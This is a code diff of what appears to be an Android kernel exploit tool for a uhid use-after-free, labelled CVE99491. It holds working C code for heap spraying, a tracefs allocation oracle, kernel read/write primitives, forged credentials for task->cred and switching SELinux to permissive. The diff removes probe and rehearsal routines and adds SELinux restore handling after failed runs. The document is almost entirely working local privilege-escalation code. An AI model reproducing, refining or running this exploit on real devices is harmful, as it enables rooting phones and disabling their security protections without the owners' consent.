@@ -169,7 +169,6 @@ extern int ko_syms_check(const char *path, const char *release, int *count_out,
 #define UHID_DATA_OFF     (g_prof.uhid_input_buf_data_off)
 #define UHID_HEAD_OFF     (g_prof.uhid_waitq_head_off)
 #define UHID_OUTQ_OFF     (g_prof.uhid_outq_off)
-#define UHID_RD_DATA_OFF  (g_prof.uhid_rd_data_off)
 #define IDX_WAITQ_LO \
     ((int)((g_prof.uhid_waitq_self - g_prof.uhid_serial_read_base_off) / 4))
 #define IDX_WAITQ_HI      (IDX_WAITQ_LO + 1)
@@ -184,12 +183,6 @@ extern int ko_syms_check(const char *path, const char *release, int *count_out,
 #define C_OFF_E           (g_prof.c_off_e)
 #define C_OFF_SCRATCH     (g_prof.c_off_scratch)
 #define C_OFF_FAKE        (g_prof.c_off_fake)
-
-/* 预演用探针区：落在 input_buf 内、但超出每次 payload 拷贝(4096B)的范围。
- *   PROBE_OFF(4200) >= 4096          -> 不会被 payload 重建覆盖
- *   86 + 4200 + 32 = 4318 < 4496(outq) -> 不碰任何结构体字段 */
-#define PROBE_OFF         (UHID_DATA_OFF + 4200)
-#define PROBE_LEN         32
 
 #define IH_DEV_OFF        (g_prof.input_handle_dev_off)
 #define IH_HANDLER_OFF    (g_prof.input_handle_handler_off)
@@ -321,7 +314,6 @@ static int qrtr_class_probe(void)
         return 1;
     return 0;
 }
-
 
 static char g_run_dir[192] = CVE99491_WORKDIR;
 static char g_run_log[224] = CVE99491_WORKDIR "/tool.log";
@@ -975,7 +967,6 @@ static int profile_check_runtime(const struct cve99491_profile *p,
     }
     return 0;
 }
-
 
 /* --- KSU path validation and CLI/env overrides ----------------------- */
 
@@ -1870,47 +1861,9 @@ struct anchor {
     char node[32];
 };
 
-/* Create an anchor device, wait for its evdev node, probe and drain. */
-/* A\u2033 宿主设备：rd_size=4096，描述符内容带 magic。
- * uhid->rd_data 是 kmemdup(rd_desc, 4096) —— 内容我们定、地址可从各自的
- * uhid_device 里读出、且是 kmalloc-4k（usersize=4096，可安全回读）。
- * 伪 cred 放进去后，链记录的类型字就变成指针的低 16 位，不再打坏邻居。 */
-#define RD_HOST_MAGIC 0x5244484f53542500ULL
-#define RD_HOST_N 16
-
-static int g_rd_fds[RD_HOST_N];
-static int g_rd_fd_n;
-static unsigned long long g_rd_host;
-
-static void rd_host_create(void) {
-    unsigned char rdesc[4096];
-    unsigned long long magic = RD_HOST_MAGIC;
-    int i;
-
-    if (g_rd_fd_n)
-        return;
-    memset(rdesc, 0, sizeof(rdesc));
-    memcpy(rdesc, &magic, 8);
-    for (i = 0; i < RD_HOST_N; i++) {
-        int fd = uhid_open();
-
-        if (fd < 0)
-            break;
-        if (uhid_create(fd, "rdhost", NULL, 0x3300u + (unsigned)i, rdesc,
-                        sizeof(rdesc)) < 0) {
-            close(fd);
-            break;
-        }
-        g_rd_fds[g_rd_fd_n++] = fd;
-    }
-    PLOG("rd_host_create n=%d\n", g_rd_fd_n);
-}
-
 static int anchor_create(struct anchor *a, unsigned index) {
     char phys[64];
 
-    if (getenv("CVE99491_RD_HUNT"))
-        rd_host_create();
     snprintf(phys, sizeof(phys), "uhid-anchor/%u/%d", index, (int)getpid());
     for (int attempt = 0; attempt < 3; attempt++) {
         char old[MAXEV][16];
@@ -2010,7 +1963,6 @@ static unsigned long long combine_base(unsigned lo, unsigned hi) {
     return (((unsigned long long)hi << 32) | lo) - UHID_WAITQ_SELF;
 }
 
-
 /* --- Tier-1 persistent chain: one teardown, then drain+respray ------- */
 
 /*
@@ -2038,7 +1990,6 @@ static void trace_reset(void);
 static int oracle_capture_begin(void);
 static int oracle_rearm(void);
 
-static int oracle_capture_touch(unsigned long long *out);
 static int oracle_capture_cands(unsigned long long out[3], int *n);
 static int oracle_free_alloc(const unsigned long long *cand, int ncand,
                              int *idx, int *cpu_out, int *alloc_hit);
@@ -2057,13 +2008,6 @@ static long now_ms(void);
 static long g_fire_cap; /* 0 = uncapped */
 static long g_spread_ms; /* >0: refires spray across all CPUs */
 static int g_oracle_disable; /* no-tracefs mode: skip the kmem oracle */
-/* Old kernels (auto-switched to tracefs) reclaim unreliably: the freed
- * input_dev often lands in a slab that is frozen on another CPU or already
- * discarded, so a 4096-object spray never touches that page.  Priming the
- * kmalloc-2k cache right before the device is created biases the allocation
- * into a fresh, nearly-empty slab; when the device closes that slab becomes
- * empty and is discarded, so the following spray reuses its page. */
-static int g_prime_slab;
 static int g_cand_cpu = -1; /* CPU where the async probe allocated the victim */
 static unsigned long long g_dbg_site, g_dbg_req, g_dbg_alloc, g_dbg_ptr;
 static int g_dbg_kind, g_dbg_count;
@@ -2141,17 +2085,6 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
     int oracle_ok = 0;
 
     nold = list_events(old);
-    if (g_prime_slab) {
-        /* Fill the current kmalloc-2k partial slabs on this CPU so the next
-         * allocation (the pad's input_dev) starts a fresh slab.  Objects are
-         * held in the socket queues, i.e. still allocated. */
-        long k = 1024;
-
-        if (spray_local(k, sp) == 0)
-            PLOG("prime k=%ld ok\n", k);
-        else
-            PLOG("prime k=%ld failed\n", k);
-    }
     fd_t = uhid_open();
     if (fd_t < 0)
         goto out;
@@ -2974,7 +2907,6 @@ static int probe_caps(unsigned long long *eff) {
  * if a read starts returning garbage again, the fix is a verified write
  * primitive, never a longer copy.
  */
-static int outq_read(struct anchor *a, unsigned char *out, size_t n);
 #define outq_read(a, out, n) \
     (outq_read_is_removed_use_outq_read_n, (int)(sizeof(*(out)) ? -1 : -1))
 
@@ -3013,7 +2945,68 @@ static void park_holder(void) {
  * that records PARKED and keeps the uhid fds; the parent exits so the adb
  * shell returns and the holder stays parked until the next reboot.
  */
-static void sel_restore_head_best_effort(void);
+/* Put the saved selinux_state head back through the chain that saved it.
+ * Used by run_tracefs, which has no pchain of its own: it delegates the whole
+ * permissive step to selinux_off_uchain(), which stashes that chain in
+ * g_abort_pa.  Returns the number of words written (0 = nothing restored). */
+static int sel_restore_head_via_abort_chain(void) {
+    unsigned w[3];
+    int k, wrote = 0;
+
+    if (!g_abort_armed || g_abort_pa == NULL || g_abort_sel == 0)
+        return 0;
+    for (k = 0; k < 3; k++) {
+        int r;
+
+        if (!(g_sel_word_mask & (1u << k)))
+            continue;
+        w[k] = (k == 0) ? sel_restore_word()
+                        : (k == 1) ? g_sel_orig2 : g_sel_orig3;
+        r = uchain_abs_defuzz(g_abort_pa, g_abort_sel + 4 * k, 0, (int)w[k]);
+        if (r < 0)
+            break;
+        wrote++;
+    }
+    if (wrote > 0) {
+        printf("[*] selinux head restored (%d word%s, mask=%d)\n",
+               wrote, wrote == 1 ? "" : "s", g_sel_word_mask);
+        PLOG("selinux head restored wrote=%d mask=%d\n", wrote,
+             g_sel_word_mask);
+        g_abort_armed = 0;
+    } else {
+        printf("[!] selinux head restore FAILED; reboot to recover\n");
+        PLOG("selinux head restore failed\n");
+    }
+    return wrote;
+}
+
+/* Per-run proof that the outq was disarmed.  late-load.sh kills the armed
+ * holder only when this file exists: the holder holds the anchor/pad fds, and
+ * uhid_char_release() kfree()s every non-NULL outq slot, so killing it before
+ * the disarm is a dangling-pointer kfree (measured: kernel panic).
+ *
+ * It cannot live in tool.log -- plog() opens with O_APPEND and never
+ * truncates, so a previous boot's success would satisfy the gate forever.
+ * main() unlinks it at startup; only a real disarm recreates it. */
+static void disarm_mark(void) {
+    char mk[256];
+    int fd;
+
+    snprintf(mk, sizeof(mk), "%s/DISARMED", g_run_dir);
+    fd = open(mk, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0644);
+    if (fd >= 0)
+        close(fd);
+    else
+        PLOG("disarm marker write failed: %s\n", strerror(errno));
+}
+
+/* Returns 1 when the 12-byte selinux_state head is back, 2 when the abort
+ * happened before the permissive step ever touched it (nothing to restore),
+ * and 0 when every restore write failed.  The caller MUST NOT flip enforcing
+ * back on a 0: that lands on "enforcing=1 with initialized=0", the worst
+ * combination there is -- see the REMOVED note below.  A 2 also must not
+ * print "restoring enforcing (was permissive)": nothing was ever permissive. */
+static int sel_restore_head_best_effort(void);
 static int restore_enforcing_try(void);
 
 static void abort_armed_and_park(const char *why)
@@ -3022,8 +3015,14 @@ static void abort_armed_and_park(const char *why) {
     pid_t pid;
 
     /* Restore the policy head first: leaving initialized=0 turns the rest of
-     * this boot into a slow death (unknown-SID flood -> black screen). */
-    sel_restore_head_best_effort();
+     * this boot into a slow death (unknown-SID flood -> black screen).
+     *
+     * head_ok gates the enforcing flip below.  When every restore write
+     * failed, initialized is still 0 and flipping enforcing back on would
+     * produce "enforcing=1 with initialized=0" -- the worst combination there
+     * is (see the REMOVED note below).  Leaving enforcing at 0 keeps the
+     * device usable until a reboot. */
+    int head_ok = sel_restore_head_best_effort();
 
     printf("[-] %s\n", why);
     PLOG("armed failure: %s\n", why);
@@ -3042,9 +3041,18 @@ static void abort_armed_and_park(const char *why) {
         /* Print *before* flipping enforcement: once enforcing is back on, this
          * process (still SECINITSID_KERNEL) is denied its own stdout writes, so
          * anything printed after the flip would disappear. */
-        printf("[*] abort: restoring enforcing (was permissive)\n");
-        fflush(NULL);
-        (void)restore_enforcing_try();
+        if (head_ok == 1) {
+            printf("[*] abort: restoring enforcing (was permissive)\n");
+            fflush(NULL);
+            (void)restore_enforcing_try();
+        } else if (head_ok == 2) {
+            printf("[*] abort before the permissive step; policy untouched\n");
+            PLOG("abort pre-permissive, policy untouched\n");
+        } else {
+            printf("[!] abort: head NOT restored, enforcing left at 0 "
+                   "(reboot to recover)\n");
+            PLOG("abort: enforcing left 0 (head restore failed)\n");
+        }
         fflush(NULL);
         _exit(1);
     }
@@ -3343,86 +3351,18 @@ static int read_static(struct pchain *pc, unsigned long long tgt,
     return rc;
 }
 
-/* --- A\u2033 step 2: hunt a 64K-aligned rd_data -----------------------
- *
- * uhid->rd_data is kmemdup(rd_desc, rd_size): a 4096-byte kmalloc-4k object
- * whose contents we choose.  Hosting the forged cred there lets the chain
- * record's EV_PWR type word become the pointer's LOW 16 bits (fake =
- * host + 0x16), so writing task->cred no longer corrupts real_cred[6..7].
- * The object must be 64K aligned; kmalloc-4k only guarantees 4K, so we
- * allocate a batch of devices and scan the neighbourhood for our magic.
- * rd_data lives in the direct map, so probing candidate addresses cannot
- * fault -- unlike task_struct/cred_jar, these objects are also usercopy
- * readable (usersize = 4096), which is what makes the scan verifiable.
- */
-static void rd_host_hunt(struct pchain *pc, unsigned long long base,
-                         long spray_n) {
-    unsigned char prev[16], rb[16];
-    unsigned long long magic = RD_HOST_MAGIC, host = 0;
-    int j, devices = 0, ours = 0, aligned = 0;
-    const int span = 48;
-
-    /* Identify our host devices by their wait_queue self pointer.
-     *
-     * init_waitqueue_head() makes waitq.head point at itself, so a candidate
-     * base B is a uhid_device iff *(B + uhid_waitq_self) == B + uhid_waitq_self
-     * -- the very relation the anchor's serial leak relies on.  Both that read
-     * and the rd_data pointer read land inside the order-2 page allocation,
-     * where usercopy is happy; only after the identity is proven do we touch
-     * rd_data (kmalloc-4k, usersize 4096, content ours).  Blind scanning of
-     * arbitrary addresses is NOT used: it can land on cred_jar/task_struct
-     * (usersize 0) and the guarded copy then aborts in usercopy. */
-    for (j = -span; j <= span; j++) {
-        unsigned long long cand, self, rd = 0, got;
-
-        if (j == 0)
-            continue;
-        cand = base + (unsigned long long)((long)j * 16384L);
-        memset(prev, 0, sizeof(prev));
-        if (read_static(pc, cand + UHID_WAITQ_SELF, prev, rb, 8, spray_n) != 0)
-            continue;
-        memcpy(&self, rb, 8);
-        if (self != cand + UHID_WAITQ_SELF)
-            continue;
-        devices++;
-        memset(prev, 0, sizeof(prev));
-        if (read_static(pc, cand + UHID_RD_DATA_OFF, prev, rb, 8, spray_n) != 0)
-            continue;
-        memcpy(&rd, rb, 8);
-        if (rd == 0 || (rd >> 48) != 0xffffULL)
-            continue;
-        memset(prev, 0, sizeof(prev));
-        if (read_static(pc, rd, prev, rb, 8, spray_n) != 0)
-            continue;
-        memcpy(&got, rb, 8);
-        if (got != magic)
-            continue;
-        ours++;
-        if ((rd & 0xffff) == 0) {
-            aligned++;
-            if (!host)
-                host = rd;
-        }
-    }
-    printf("[+] rd_host: devices=%d ours=%d aligned=%d host=%#llx\n", devices,
-           ours, aligned, host);
-    PLOG("rd_host devices=%d ours=%d aligned=%d host=%#llx\n", devices, ours,
-         aligned, host);
-    g_rd_host = host;
-}
-
 /*
  * Put selinux_state's 12-byte head back from a failure path.  Same constants as
  * the success path (enforcing stays off; initialized=1 plus the policycap /
  * android-netlink bytes a live system needs).  Every step tolerates failure: a
  * missed chain write must never turn an abort into a panic.
  */
-static void sel_restore_head_best_effort(void) {
+static int sel_restore_head_best_effort(void) {
     unsigned w[3];
     int i, k;
 
     if (!g_abort_armed || g_abort_pa == NULL || g_abort_sel == 0)
-        return;
+        return 2;   /* never armed: the head was not touched, nothing to restore */
 
     /* Build the head to write from the values saved at the permissive step:
      * forcing initialized=1 by *offset* works on every layout (6.6: +1,
@@ -3447,8 +3387,6 @@ static void sel_restore_head_best_effort(void) {
          * restore attempt write=-1 now=0"). */
         if (io >= 0 && io < 12) hb[io] = 1;   /* policy must look loaded */
     }
-
-    int wrote_ok = 0;
 
     for (i = 0; i < 3; i++) {
         int r = 0;
@@ -3479,7 +3417,6 @@ static void sel_restore_head_best_effort(void) {
         }
         if (r < 0)
             continue;
-        wrote_ok = 1;
         usleep(1000);
         /* No read-back: a chain read here can land on a small slab object and
          * trip hardened usercopy (kernel BUG at mm/usercopy.c:101 — that is
@@ -3488,19 +3425,18 @@ static void sel_restore_head_best_effort(void) {
         printf("[*] selinux head written = %#x %#x %#x\n", w[0], w[1], w[2]);
         PLOG("selinux head written %#x %#x %#x\n", w[0], w[1], w[2]);
         g_abort_armed = 0;
-        return;
-    }
-    if (wrote_ok) {
-        /* The chain read-back is documented to return garbage on some kernels
-         * (6.1 included).  The three writes going through is the best signal we
-         * have; treat it as success and let the caller verify via selinuxfs. */
-        printf("[*] selinux head written (read-back unverified)\n");
-        PLOG("selinux head written unverified\n");
-        g_abort_armed = 0;
-        return;
+        return 1;
+
     }
     printf("[*] selinux head restore missed (all writes failed)\n");
     PLOG("selinux head restore missed\n");
+    /* initialized is still 0.  The caller must leave enforcing at 0: flipping
+     * it back on top of an uninitialized policy is the one combination that
+     * bricks a running system (unknown-SID flood, init cannot set properties,
+     * system_server dies).  Permissive + initialized=0 at least keeps the
+     * device usable until the next reboot. */
+    printf("[!] initialized still 0: leaving enforcing at 0 (reboot to recover)\n");
+    return 0;
 }
 
 /*
@@ -3569,138 +3505,6 @@ static int find_uinput_dev(struct pchain *pc, unsigned long long slide,
  * trusted.  No event is injected into the uinput device between the two
  * halves, so the intermediate pointer is never dereferenced.
  */
-
-/* --- CVE99491_REHEARSE=N: 高 N 采样（只写我们自己的 scratch）--------
- *
- * 偶发失败的根子在"链写/链读偶尔不落地"。一次真机 fire 只能得到 1 个
- * 样本（要重启），但**原语的命中率可以在同一个 boot 里测几百次**：
- * 目标永远是我们自己的 scratch（anchor payload 区），不碰任何内核结构。
- */
-static void rehearse_chain(struct pchain *pa, unsigned long long slide,
-                           int iters) {
-    unsigned long long scratch = pa->base + PROBE_OFF;
-    unsigned char prev[16], out[16];
-    int rec_ok = 0, rec_n = 0, abs_ok = 0, abs_n = 0;
-    int rd_u_ok = 0, rd_u_n = 0, rd_p_ok = 0, rd_p_n = 0;
-
-    printf("[rehearse] iters=%d probe=%#llx (off=%#x, payload covers <4096)\n",
-           iters, scratch, (unsigned)(PROBE_OFF - UHID_DATA_OFF));
-    /* 只读模式：只测"链读"本身的命中率（零写入、零风险）。
-     * 目标用 selinux_state（静态 .data，usercopy 不检查，读多少都安全）。 */
-    if (getenv("CVE99491_REHEARSE_RO")) {
-        unsigned long long tgt = SYM_SELINUX_STATE + slide;
-        unsigned char pv[16], ov[16];
-        unsigned long long ref = 0, g = 0;
-        int ok = 0, fail = 0, first = 0;
-
-        for (int k = 0; k < iters; k++) {
-            memset(pv, 0xAA, sizeof(pv));
-            memset(ov, 0, sizeof(ov));
-            if (uchain_read(pa, tgt, pv, ov, 8) == 0) {
-                memcpy(&g, ov, 8);
-                if (!first) {
-                    ref = g;
-                    first = 1;
-                }
-                if (g == ref)
-                    ok++;
-                else
-                    fail++;
-            } else {
-                fail++;
-            }
-        }
-        printf("[rehearseRO] ref=%#llx ok=%d fail=%d /%d  miss=%d%%\n", ref,
-               ok, fail, iters, iters ? (fail * 100) / iters : 0);
-        PLOG("rehearseRO ref=%#llx ok=%d fail=%d\n", ref, ok, fail);
-        fflush(NULL);
-        _exit(0);
-    }
-
-
-    PLOG("rehearse iters=%d probe=%#llx\n", iters, scratch);
-
-    /* 区域自检：写一次 -> 回读；再做一次无关链写 -> 再回读。
-     * 两次一致才说明这块区域不会被 payload 重建覆盖，后面的采样才可信。 */
-    {
-        unsigned char a8[16], b8[16];
-        unsigned long long g1 = 0, g2 = 0;
-        unsigned long long want = (0xdeadbeefULL << 32) | (0x1234ULL << 16) | 0x0016ULL;
-
-        memset(a8, 0xAA, sizeof(a8));
-        memset(b8, 0xAA, sizeof(b8));
-        uchain_re(pa, scratch, EV_PWR, 0x1234, (int)0xdeadbeefu);
-        if (uchain_read(pa, scratch, a8, b8, 8) == 0)
-            memcpy(&g1, b8, 8);
-        memset(a8, 0xAA, sizeof(a8));
-        memset(b8, 0xAA, sizeof(b8));
-        uchain_re(pa, scratch + 64, EV_PWR, 0x7777, (int)0x55556666u);
-        if (uchain_read(pa, scratch, a8, b8, 8) == 0)
-            memcpy(&g2, b8, 8);
-        printf("[probe] want=%#llx after-write=%#llx after-rebuild=%#llx -> %s\n",
-               want, g1, g2,
-               (g1 == g2 && g1 == want) ? "SURVIVES"
-                                        : (g1 == g2 ? "STABLE-BUT-ODD"
-                                                    : "CLOBBERED"));
-        PLOG("probe survive=%d g1=%#llx g2=%#llx\n", (g1 == g2 && g1 == want),
-             g1, g2);
-    }
-    for (int k = 0; k < iters; k++) {
-        unsigned long long tgt = scratch + (unsigned long long)(k % 8) * 16;
-        unsigned canary_lo = (unsigned)(0x7000u + (unsigned)(k & 0xfff));
-        unsigned canary_hi = (int)(0x11220000u + (unsigned)k);
-        unsigned long long want =
-            ((unsigned long long)(unsigned)canary_hi << 32) |
-            ((unsigned long long)canary_lo << 16) | 0x0016ULL;
-        unsigned long long got = 0;
-        unsigned val = 0xdead0000u + (unsigned)k;
-
-        /* 1) 8 字节记录写 + 两种回读 */
-        if (uchain_re(pa, tgt, EV_PWR, canary_lo, (int)canary_hi) == 0) {
-            rec_n++;
-            memset(prev, 0xAA, sizeof(prev));
-            memset(out, 0, sizeof(out));
-            if (uchain_read(pa, tgt, prev, out, 8) == 0) {
-                rd_u_n++;
-                memcpy(&got, out, 8);
-                if (got == want) {
-                    rec_ok++;
-                    rd_u_ok++;
-                }
-            }
-            memset(prev, 0xAA, sizeof(prev));
-            memset(out, 0, sizeof(out));
-            if (pchain_read_n(pa, tgt, prev, out, 8, 4096) == 0) {
-                rd_p_n++;
-                memcpy(&got, out, 8);
-                if (got == want)
-                    rd_p_ok++;
-            }
-        }
-        /* 2) 4 字节 ABS 写 + 回读 */
-        {
-            unsigned long long atgt = tgt - 8;
-            unsigned long long g2 = 0;
-
-            if (uchain_re(pa, atgt, EV_ABS, 0, (int)val) == 0) {
-                abs_n++;
-                memset(prev, 0xAA, sizeof(prev));
-                memset(out, 0, sizeof(out));
-                if (uchain_read(pa, atgt, prev, out, 4) == 0) {
-                    memcpy(&g2, out, 4);
-                    if ((unsigned)g2 == val)
-                        abs_ok++;
-                }
-            }
-        }
-    }
-    printf("[rehearse] rec write ok=%d/%d | uchain_read match=%d/%d | "
-           "pchain_read match=%d/%d | abs write ok=%d/%d\n",
-           rec_ok, rec_n, rd_u_ok, rd_u_n, rd_p_ok, rd_p_n, abs_ok, abs_n);
-    PLOG("rehearse rec=%d/%d urd=%d/%d prd=%d/%d abs=%d/%d\n", rec_ok, rec_n,
-         rd_u_ok, rd_u_n, rd_p_ok, rd_p_n, abs_ok, abs_n);
-    fflush(NULL);
-}
 
 static int uchain_setup(struct pchain *pc, unsigned long long slide,
                         long spray_n) {
@@ -3914,97 +3718,6 @@ static int trace_probe_event_enable(int enable) {
         trace_reset();
     }
     return 0;
-}
-
-static int trace_probe_scan(const unsigned char *b, size_t n, int cpu) {
-    int found = 0;
-
-    for (size_t base = 0; base + TR_PAGE <= n; base += TR_PAGE) {
-        unsigned long long commit = trace_u64(b, base + 8);
-        size_t o = base + 16, end = base + 16 + commit;
-
-        if (end > base + TR_PAGE)
-            end = base + TR_PAGE;
-        while (o + 4 <= end) {
-            unsigned hdr = trace_u32(b, o), tl = hdr & 31;
-            unsigned td = hdr >> 5;
-            size_t total;
-            int data = 0;
-
-            if (tl == 29) {
-                if (!td)
-                    break;
-                total = 4 + trace_u32(b, o + 4);
-            } else if (tl == 30 || tl == 31) {
-                total = 8;
-            } else if (tl == 0) {
-                total = 4 + trace_u32(b, o + 4);
-                data = 1;
-            } else {
-                total = 4 + tl * 4;
-                data = 1;
-            }
-            size_t p = o + (tl == 0 ? 8 : 4);
-            if (data && total >= 40 && p + 40 <= end) {
-                unsigned long long site = trace_u64(b, p + 8);
-                unsigned long long ptr = trace_u64(b, p + 16);
-                unsigned long long req = trace_u64(b, p + 24);
-                unsigned long long alloc = trace_u64(b, p + 32);
-
-                if (req == TRACE_PROBE_INPUT_REQ && alloc == 2048) {
-                    printf("[trace-probe] cpu=%d ptr=%#llx req=%llu alloc=%llu "
-                           "site=%#llx\n", cpu, ptr, req, alloc, site);
-                    found++;
-                }
-            }
-            if (total < 4)
-                break;
-            o += total;
-        }
-    }
-    return found;
-}
-
-static int trace_probe(void) {
-    int fd = uhid_open();
-    unsigned char *buf;
-    int found = 0;
-
-    if (fd < 0) {
-        printf("[trace-probe] result=fail uhid_open\n");
-        return 1;
-    }
-    printf("[trace-probe] input_dev req=%d alloc=2048\n",
-           TRACE_PROBE_INPUT_REQ);
-    trace_probe_event_enable(1);
-    trace_wr(TR_PATH "/tracing_on", "1");
-    if (uhid_create(fd, NAME_TOUCH, PHYS_COMMON, 0x1101, rdesc_touch,
-                    sizeof(rdesc_touch)) < 0) {
-        printf("[trace-probe] result=fail uhid_create\n");
-        trace_wr(TR_PATH "/tracing_on", "0");
-        trace_probe_event_enable(0);
-        close(fd);
-        return 1;
-    }
-    pump_until_start(fd, now_ms() + 2000);
-    usleep(100000);
-    trace_wr(TR_PATH "/tracing_on", "0");
-    buf = malloc(4 << 20);
-    if (buf) {
-        for (int c = 0; c < 8; c++) {
-            long n = trace_read_cpu(c, buf, 4 << 20);
-
-            if (n > 0)
-                found += trace_probe_scan(buf, (size_t)n, c);
-        }
-        free(buf);
-    }
-    trace_probe_event_enable(0);
-    uhid_destroy(fd);
-    close(fd);
-    printf("[trace-probe] result=%s matches=%d\n", found ? "ok" : "empty",
-           found);
-    return found ? 0 : 1;
 }
 
 /* --- tracefs reclaim oracle ------------------------------------------ */
@@ -4253,16 +3966,6 @@ static int oracle_capture_cands(unsigned long long out[3], int *n_out) {
         }
     }
     return -1;
-}
-
-static int oracle_capture_touch(unsigned long long *out) {
-    unsigned long long c[3];
-    int n = 0;
-
-    if (oracle_capture_cands(c, &n) < 0)
-        return -1;
-    *out = c[1];
-    return 0;
 }
 
 /* One ring buffer can contain both the close-time kfree of the touch
@@ -4557,436 +4260,6 @@ static int reclaim_sysfs_bound(unsigned long *bound) {
 
 /* --- reclaim timing probe (measurement only) ------------------------- */
 
-/*
- * Measures where the touch input_dev is freed and whether a spray skb
- * lands in that slot.  The evdev fd holds the input_dev alive across the
- * UHID destroy; closing it (after the other openers are gone) should
- * perform the kfree on this task's CPU.  No pad report is sent, so this
- * never walks the dangling chain.
- */
-struct reclaim_probe_opts {
-    int hold;
-    int pad;
-    int wait_ms;
-    int spray_n;
-    int cpu;
-    int allcpu;
-    int spread_ms;
-    int kfree;
-    int noclose;
-    int freedelay;
-    int fill;
-    int inotify;
-    int inotify_timeout;
-};
-
-static int probe_event_num(const char *name) {
-    int n = 0;
-    const char *p = name;
-
-    while (*p && (*p < '0' || *p > '9'))
-        p++;
-    while (*p >= '0' && *p <= '9')
-        n = n * 10 + (*p++ - '0');
-    return n;
-}
-
-/*
- * The wacom probe allocates pen, touch and pad inputs but only registers
- * the type(s) present in the descriptor.  The touch descriptor registers
- * exactly one node, named "... Finger"; prefer that name and fall back to
- * the first node carrying the pair phys.
- */
-static int probe_second_new_event(const char old[MAXEV][16], int nold,
-                                  char *out, size_t outsz,
-                                  char *name, size_t namesz) {
-    char cur[MAXEV][16], fresh[MAXEV][16];
-    int n = list_events(cur);
-    int m = 0;
-    char first_path[32] = "", first_name[64] = "";
-
-    for (int i = 0; i < n; i++) {
-        int seen = 0;
-
-        for (int j = 0; j < nold; j++)
-            if (!strcmp(cur[i], old[j])) {
-                seen = 1;
-                break;
-            }
-        if (!seen && m < MAXEV)
-            snprintf(fresh[m++], 16, "%s", cur[i]);
-    }
-    for (int i = 0; i < m; i++)
-        for (int j = i + 1; j < m; j++)
-            if (probe_event_num(fresh[j]) < probe_event_num(fresh[i])) {
-                char t[16];
-
-                snprintf(t, sizeof(t), "%s", fresh[i]);
-                snprintf(fresh[i], sizeof(fresh[i]), "%s", fresh[j]);
-                snprintf(fresh[j], sizeof(fresh[j]), "%s", t);
-            }
-    for (int i = 0; i < m; i++) {
-        char path[32], phys[64] = "", nm[64] = "";
-        int fd, match;
-
-        snprintf(path, sizeof(path), "/dev/input/%s", fresh[i]);
-        fd = open(path, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
-        if (fd >= 0) {
-            ioctl(fd, EVIOCGPHYS(sizeof(phys) - 1), phys);
-            ioctl(fd, EVIOCGNAME(sizeof(nm) - 1), nm);
-        }
-        match = fd >= 0 && !strcmp(phys, PHYS_COMMON);
-        printf("[reclaim] node=%s fd=%d phys=\"%s\" name=\"%s\" match=%d\n",
-               path, fd, phys, nm, match);
-        if (fd >= 0)
-            close(fd);
-        if (!match)
-            continue;
-        if (!first_path[0]) {
-            snprintf(first_path, sizeof(first_path), "%s", path);
-            snprintf(first_name, sizeof(first_name), "%s", nm);
-        }
-        if (strstr(nm, "Finger") || strstr(nm, "touch")) {
-            snprintf(out, outsz, "%s", path);
-            snprintf(name, namesz, "%s", nm);
-            return 0;
-        }
-    }
-    if (first_path[0]) {
-        snprintf(out, outsz, "%s", first_path);
-        snprintf(name, namesz, "%s", first_name);
-        return 0;
-    }
-    return -1;
-}
-
-/* Print every kfree record at `ptr`; kmem:kfree has call_site+ptr only, so
- * its record is shorter than an allocation record. */
-static int probe_scan_free(const unsigned char *b, size_t n,
-                           unsigned long long ptr, int cpu) {
-    int found = 0;
-
-    for (size_t base = 0; base + TR_PAGE <= n; base += TR_PAGE) {
-        unsigned long long commit = trace_u64(b, base + 8);
-        size_t o = base + 16, end = base + 16 + commit;
-
-        if (end > base + TR_PAGE)
-            end = base + TR_PAGE;
-        while (o + 4 <= end) {
-            unsigned hdr = trace_u32(b, o), tl = hdr & 31;
-            unsigned td = hdr >> 5;
-            size_t total;
-            int data = 0;
-
-            if (tl == 29) {
-                if (!td)
-                    break;
-                total = 4 + trace_u32(b, o + 4);
-            } else if (tl == 30 || tl == 31) {
-                total = 8;
-            } else if (tl == 0) {
-                total = 4 + trace_u32(b, o + 4);
-                data = 1;
-            } else {
-                total = 4 + tl * 4;
-                data = 1;
-            }
-            size_t p = o + (tl == 0 ? 8 : 4);
-            if (data && total >= 24 && total < 40 && p + 24 <= end &&
-                trace_u64(b, p + 16) == ptr) {
-                printf("[reclaim] free cpu=%d ptr=%#llx site=%#llx "
-                       "total=%zu\n", cpu, ptr, trace_u64(b, p + 8), total);
-                found++;
-            }
-            if (total < 4)
-                break;
-            o += total;
-        }
-    }
-    return found;
-}
-
-/* Print every 2k allocation record at `ptr`; return the match count. */
-static int probe_scan_ptr(const unsigned char *b, size_t n,
-                          unsigned long long ptr, int cpu) {
-    int found = 0;
-
-    for (size_t base = 0; base + TR_PAGE <= n; base += TR_PAGE) {
-        unsigned long long commit = trace_u64(b, base + 8);
-        size_t o = base + 16, end = base + 16 + commit;
-
-        if (end > base + TR_PAGE)
-            end = base + TR_PAGE;
-        while (o + 4 <= end) {
-            unsigned hdr = trace_u32(b, o), tl = hdr & 31;
-            unsigned td = hdr >> 5;
-            size_t total;
-            int data = 0;
-
-            if (tl == 29) {
-                if (!td)
-                    break;
-                total = 4 + trace_u32(b, o + 4);
-            } else if (tl == 30 || tl == 31) {
-                total = 8;
-            } else if (tl == 0) {
-                total = 4 + trace_u32(b, o + 4);
-                data = 1;
-            } else {
-                total = 4 + tl * 4;
-                data = 1;
-            }
-            size_t p = o + (tl == 0 ? 8 : 4);
-            if (data && total >= 40 && p + 40 <= end &&
-                trace_u64(b, p + 16) == ptr &&
-                trace_u64(b, p + 32) == 2048) {
-                printf("[reclaim] rec cpu=%d ptr=%#llx req=%llu alloc=%llu "
-                       "site=%#llx\n", cpu, ptr,
-                       trace_u64(b, p + 24), trace_u64(b, p + 32),
-                       trace_u64(b, p + 8));
-                found++;
-            }
-            if (total < 4)
-                break;
-            o += total;
-        }
-    }
-    return found;
-}
-
-static int reclaim_probe(int argc, char **argv) {
-    struct reclaim_probe_opts o = { .hold = 1, .pad = 0, .wait_ms = 300,
-                                    .spray_n = 1, .cpu = 0, .allcpu = 0,
-                                    .spread_ms = 0, .kfree = 0, .noclose = 0,
-                                    .freedelay = 100, .fill = 0,
-                                    .inotify = 0, .inotify_timeout = 3000 };
-    char old[MAXEV][16], node[32] = "", name[64] = "";
-    unsigned long long touch = 0;
-    unsigned char *spray_buf, *rb;
